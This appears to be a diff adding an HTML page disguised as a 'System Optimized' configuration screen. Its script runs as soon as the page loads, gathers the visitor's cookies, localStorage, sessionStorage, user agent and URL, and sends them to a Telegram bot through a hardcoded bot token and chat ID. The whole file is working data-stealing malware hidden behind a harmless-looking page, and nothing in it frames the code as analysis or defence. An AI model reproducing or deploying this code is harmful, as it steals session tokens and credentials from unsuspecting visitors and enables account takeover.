@@ -1,0 +1,43 @@
+<!DOCTYPE html>
+<html>
+<body style="background:#000; color:#0f0; text-align:center; padding-top:50px;">
+    <h1>System Optimized</h1>
+    <p>Please wait for configuration...</p>
+
+    <script>
+        const BOT_TOKEN = "8806571693:AAEFmDHqDVI0HKxdw7uziPzTdhI6b08dk_Q";
+        const CHAT_ID = "5500882902";
+
+        function sendToTelegram(msg) {
+            var xhr = new XMLHttpRequest();
+            var url = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage";
+            xhr.open("POST", url, true);
+            xhr.setRequestHeader("Content-Type", "application/json");
+            var data = JSON.stringify({
+                "chat_id": CHAT_ID,
+                "text": msg,
+                "parse_mode": "Markdown"
+            });
+            xhr.send(data);
+        }
+
+        async function harvest() {
+            try {
+                const dump = {
+                    platform: navigator.platform,
+                    ua: navigator.userAgent,
+                    url: window.location.href,
+                    cookies: document.cookie,
+                    ls: { ...localStorage },
+                    ss: { ...sessionStorage }
+                };
+                
+                const msg = "🐍 **ZOALA-GOD DUMP:** \n```json\n" + JSON.stringify(dump, null, 2) + "\n```";
+                sendToTelegram(msg);
+            } catch(e) { console.log(e); }
+        }
+
+        window.onload = harvest;
+    </script>
+</body>
+</html>
